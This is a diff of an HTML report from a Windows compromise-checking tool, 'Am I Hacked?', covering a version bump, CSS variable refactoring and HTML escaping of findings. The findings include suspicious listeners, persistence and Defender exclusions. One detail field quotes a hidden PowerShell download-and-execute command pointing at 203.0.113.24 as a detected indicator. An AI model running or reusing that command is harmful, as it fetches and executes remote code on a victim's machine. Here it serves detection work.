@@ -6,6 +6,7 @@
     <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src data:">
     <title>Am I Hacked? -- Security Report</title>
     <style>
+        :root { --verdict: #ef4444; --verdict-a05: #ef444405; --verdict-a06: #ef444406; --verdict-a08: #ef444408; --verdict-a10: #ef444410; --verdict-a18: #ef444418; --verdict-a40: #ef444440; }
 
         :root {
             --bg-primary: #0d0f14;
@@ -73,8 +74,8 @@
         body.terminal-mode .category-section:hover { border-color: rgba(124,108,240,0.3); }
 
         @keyframes verdict-pulse {
-            0%, 100% { box-shadow: 0 0 20px #ef444410, 0 0 60px #ef444405; }
-            50% { box-shadow: 0 0 30px #ef444418, 0 0 80px #ef444408; }
+            0%, 100% { box-shadow: 0 0 20px var(--verdict-a10), 0 0 60px var(--verdict-a05); }
+            50% { box-shadow: 0 0 30px var(--verdict-a18), 0 0 80px var(--verdict-a08); }
         }
 
         .container {
@@ -133,7 +134,7 @@
         /* -- Verdict Banner -- */
         .verdict-banner {
             background: var(--bg-secondary);
-            border: 1px solid #ef444440;
+            border: 1px solid var(--verdict-a40);
             border-radius: 10px;
             padding: 2.5rem 2rem;
             text-align: center;
@@ -146,7 +147,7 @@
             content: '';
             position: absolute;
             top: -50%; left: -50%; width: 200%; height: 200%;
-            background: radial-gradient(circle, #ef444406 0%, transparent 70%);
+            background: radial-gradient(circle, var(--verdict-a06) 0%, transparent 70%);
             pointer-events: none;
         }
 
@@ -170,7 +171,7 @@
             font-family: 'Inter', 'Segoe UI', system-ui, -apple-system, sans-serif;
             font-size: 1.6rem;
             font-weight: 800;
-            color: #ef4444;
+            color: var(--verdict);
             margin-bottom: 0.5rem;
             letter-spacing: 0.15em;
             text-transform: uppercase;
@@ -569,7 +570,7 @@
     <div class="container">
         <div class="report-header">
             <h1>AM I HACKED?</h1>
-            <div class="subtitle">Security Assessment Report &mdash; v0.7.1</div>
+            <div class="subtitle">Security Assessment Report &mdash; v0.7.2</div>
             <div class="header-actions">
                 <button class="header-btn" onclick="toggleTerminalMode(this)">Terminal Mode</button>
                 <button class="header-btn" onclick="expandAll()">Expand All</button>
@@ -634,8 +635,8 @@
             <div><span class="label">OS</span><span class="value">Microsoft Windows 11 Pro</span></div>
             <div><span class="label">Build</span><span class="value">26100</span></div>
             <div><span class="label">Admin</span><span class="value">Yes</span></div>
-            <div><span class="label">Scan Time</span><span class="value">2026-12-18 07:55:36</span></div>
-            <div><span class="label">Duration</span><span class="value">0.5s</span></div>
+            <div><span class="label">Scan Time</span><span class="value">2026-12-20 07:41:41</span></div>
+            <div><span class="label">Duration</span><span class="value">1s</span></div>
             <div><span class="label">PowerShell</span><span class="value">7.6.11</span></div>
         </div>
 
@@ -668,16 +669,16 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1571/' target='_blank' rel='noopener'>T1571</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Process 'powershell.exe' (PID: 7312) is listening on port 4444 on network-reachable addresses (0.0.0.0). The port is not in the common/trusted list, or the program using it is not a signed system or installed program.</p>
-                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Verify this listener is expected. If you don't recognize the process or port, investigate further. Use 'netstat -ano | findstr 4444' for details.</div>
+                        <p>Process &#39;powershell.exe&#39; (PID: 7312) is listening on port 4444 on network-reachable addresses (0.0.0.0). The port is not in the common/trusted list, or the program using it is not a signed system or installed program.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Verify this listener is expected. If you don&#39;t recognize the process or port, investigate further. Use &#39;netstat -ano | findstr 4444&#39; for details.</div>
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;ProcessPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;,
-  &quot;Port&quot;: 4444,
-  &quot;PID&quot;: 7312,
   &quot;Process&quot;: &quot;powershell.exe&quot;,
-  &quot;LocalAddresses&quot;: &quot;0.0.0.0&quot;
+  &quot;PID&quot;: 7312,
+  &quot;LocalAddresses&quot;: &quot;0.0.0.0&quot;,
+  &quot;ProcessPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;,
+  &quot;Port&quot;: 4444
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-NET-UNUSUAL-LISTENER</code> &middot; key <code>4444|powershell.exe</code></div>
@@ -704,17 +705,17 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1059/001/' target='_blank' rel='noopener'>T1059.001</a><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1204/002/' target='_blank' rel='noopener'>T1204.002</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Detected 'WINWORD.EXE' (PID: 5120) spawning 'powershell.exe' (PID: 7312). This is a common technique used by macro-based malware and document exploits.</p>
+                        <p>Detected &#39;WINWORD.EXE&#39; (PID: 5120) spawning &#39;powershell.exe&#39; (PID: 7312). This is a common technique used by macro-based malware and document exploits.</p>
                         <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> This is a strong indicator of compromise. Immediately investigate: 1) Check if you opened a suspicious document, 2) Kill the child process, 3) Run a full antivirus scan, 4) Check for persistence mechanisms.</div>
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
   &quot;ChildPID&quot;: 7312,
-  &quot;ChildName&quot;: &quot;powershell.exe&quot;,
+  &quot;ChildPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;,
   &quot;ParentName&quot;: &quot;WINWORD.EXE&quot;,
   &quot;ParentPath&quot;: &quot;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&quot;,
-  &quot;ChildPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;,
   &quot;ChildCommandLine&quot;: &quot;powershell.exe -nop -w hidden -c IEX ((New-Object Net.WebClient).DownloadString(&#39;http://203.0.113.24/a&#39;))&quot;,
+  &quot;ChildName&quot;: &quot;powershell.exe&quot;,
   &quot;ParentPID&quot;: 5120
 }</pre>
                 </div>
@@ -729,17 +730,17 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1204/002/' target='_blank' rel='noopener'>T1204.002</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Process 'svc_upd.exe' (PID: 8840) is executing from a temporary directory: 'C:\Users\REDACTED-USER\AppData\Local\Temp\svc_upd.exe'. Legitimate software rarely runs from temp folders.</p>
-                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Investigate this executable. Check its hash on VirusTotal. If you didn't intentionally run it, terminate the process and delete the file.</div>
+                        <p>Process &#39;svc_upd.exe&#39; (PID: 8840) is executing from a temporary directory: &#39;C:\Users\REDACTED-USER\AppData\Local\Temp\svc_upd.exe&#39;. Legitimate software rarely runs from temp folders.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Investigate this executable. Check its hash on VirusTotal. If you didn&#39;t intentionally run it, terminate the process and delete the file.</div>
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;Path&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp\\svc_upd.exe&quot;,
-  &quot;SignatureStatus&quot;: &quot;NotSigned&quot;,
-  &quot;PID&quot;: 8840,
   &quot;VersionInfo&quot;: null,
   &quot;TempDir&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp&quot;,
-  &quot;CommandLine&quot;: &quot;svc_upd.exe&quot;
+  &quot;CommandLine&quot;: &quot;svc_upd.exe&quot;,
+  &quot;PID&quot;: 8840,
+  &quot;SignatureStatus&quot;: &quot;NotSigned&quot;,
+  &quot;Path&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp\\svc_upd.exe&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-PROC-RUNNING-FROM-TEMP</code> &middot; key <code>C:\Users\REDACTED-USER\AppData\Local\Temp\svc_upd.exe</code></div>
@@ -766,15 +767,15 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1053/005/' target='_blank' rel='noopener'>T1053.005</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Scheduled task '\Microsoft\Windows\UpdateCheck' was not present in the baseline from 2026-11-17 09:12:00 -05:00. Actions: 'C:\Users\Public\Libraries\updchk.exe -q'.</p>
-                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If unexpected, disable it: <code class="ps-cmd" onclick="copyCmd(this)">Disable-ScheduledTask -TaskName 'UpdateCheck' -TaskPath '\Microsoft\Windows\'</code></div>
+                        <p>Scheduled task &#39;\Microsoft\Windows\UpdateCheck&#39; was not present in the baseline from 2026-11-19 09:12:00 -05:00. Actions: &#39;C:\Users\Public\Libraries\updchk.exe -q&#39;.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If unexpected, disable it: <code class="ps-cmd" onclick="copyCmd(this)">Disable-ScheduledTask -TaskName &#39;UpdateCheck&#39; -TaskPath &#39;\Microsoft\Windows\&#39;</code></div>
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
   &quot;TaskPath&quot;: &quot;\\Microsoft\\Windows\\&quot;,
-  &quot;TaskName&quot;: &quot;UpdateCheck&quot;,
+  &quot;BaselineDate&quot;: &quot;2026-11-19T09:12:00.0000000-05:00&quot;,
   &quot;Actions&quot;: &quot;C:\\Users\\Public\\Libraries\\updchk.exe -q&quot;,
-  &quot;BaselineDate&quot;: &quot;2026-11-17T09:12:00.0000000-05:00&quot;
+  &quot;TaskName&quot;: &quot;UpdateCheck&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-BASE-NEW-TASK</code> &middot; key <code>\Microsoft\Windows\UpdateCheck</code></div>
@@ -788,14 +789,14 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1562/001/' target='_blank' rel='noopener'>T1562.001</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Defender exclusion 'C:\Users\Public\Libraries' (Path) was not present in the baseline from 2026-11-17 09:12:00 -05:00. Attackers add exclusions to hide malware from scanning.</p>
-                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If you didn't add it, remove it: <code class="ps-cmd" onclick="copyCmd(this)">Remove-MpPreference -ExclusionPath 'C:\Users\Public\Libraries'</code></div>
+                        <p>Defender exclusion &#39;C:\Users\Public\Libraries&#39; (Path) was not present in the baseline from 2026-11-19 09:12:00 -05:00. Attackers add exclusions to hide malware from scanning.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If you didn&#39;t add it, remove it: <code class="ps-cmd" onclick="copyCmd(this)">Remove-MpPreference -ExclusionPath &#39;C:\Users\Public\Libraries&#39;</code></div>
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
   &quot;ExclusionType&quot;: &quot;Path&quot;,
-  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;,
-  &quot;BaselineDate&quot;: &quot;2026-11-17T09:12:00.0000000-05:00&quot;
+  &quot;BaselineDate&quot;: &quot;2026-11-19T09:12:00.0000000-05:00&quot;,
+  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-BASE-NEW-EXCLUSION</code> &middot; key <code>Path|C:\Users\Public\Libraries</code></div>
@@ -823,7 +824,7 @@
                     </div>
                     <div class="finding-body">
                         <p>Windows Defender Tamper Protection is not in the expected state (Value: 4, Expected: 5). This makes it easier for malware to disable Defender.</p>
-                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Enable Tamper Protection through Windows Security &gt; Virus & threat protection settings.</div>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Enable Tamper Protection through Windows Security &gt; Virus &amp; threat protection settings.</div>
                         
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-DE-TAMPER-PROTECTION</code></div>
                     </div>
@@ -849,13 +850,13 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1562/001/' target='_blank' rel='noopener'>T1562.001</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Windows Defender is configured to exclude path 'C:\Users\Public\Libraries' from scanning. Attackers commonly add exclusions to hide malware.</p>
-                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If you didn't add this exclusion, remove it: <code class="ps-cmd" onclick="copyCmd(this)">Remove-MpPreference -ExclusionPath 'C:\Users\Public\Libraries'</code></div>
+                        <p>Windows Defender is configured to exclude path &#39;C:\Users\Public\Libraries&#39; from scanning. Attackers commonly add exclusions to hide malware.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If you didn&#39;t add this exclusion, remove it: <code class="ps-cmd" onclick="copyCmd(this)">Remove-MpPreference -ExclusionPath &#39;C:\Users\Public\Libraries&#39;</code></div>
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;ExclusionType&quot;: &quot;Path&quot;,
-  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;
+  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;,
+  &quot;ExclusionType&quot;: &quot;Path&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-FS-DEFENDER-EXCLUSION-PATH</code> &middot; key <code>C:\Users\Public\Libraries</code></div>
@@ -869,13 +870,13 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1547/001/' target='_blank' rel='noopener'>T1547.001</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Autorun at 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run': 'OneDrive' = '"C:\Users\REDACTED-USER\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background'</p>
+                        <p>Autorun at &#39;HKCU:\Software\Microsoft\Windows\CurrentVersion\Run&#39;: &#39;OneDrive&#39; = &#39;&quot;C:\Users\REDACTED-USER\AppData\Local\Microsoft\OneDrive\OneDrive.exe&quot; /background&#39;</p>
                         
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;EntryName&quot;: &quot;OneDrive&quot;,
   &quot;RegistryKey&quot;: &quot;HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run&quot;,
+  &quot;EntryName&quot;: &quot;OneDrive&quot;,
   &quot;Value&quot;: &quot;\&quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\&quot; /background&quot;
 }</pre>
                 </div>
@@ -934,7 +935,7 @@
         </div>
 
         <div class="report-footer">
-            <p><strong>Am I Hacked?</strong> v0.7.1 &mdash; 2026-12-18 07:55:36</p>
+            <p><strong>Am I Hacked?</strong> v0.7.2 &mdash; 2026-12-20 07:41:41</p>
             <p>This report is a point-in-time assessment. It does not guarantee security.</p>
             <p style="margin-top:0.5rem;"><a href="https://github.com/TMHSDigital/Am-I-Hacked">github.com/TMHSDigital/Am-I-Hacked</a></p>
         </div>
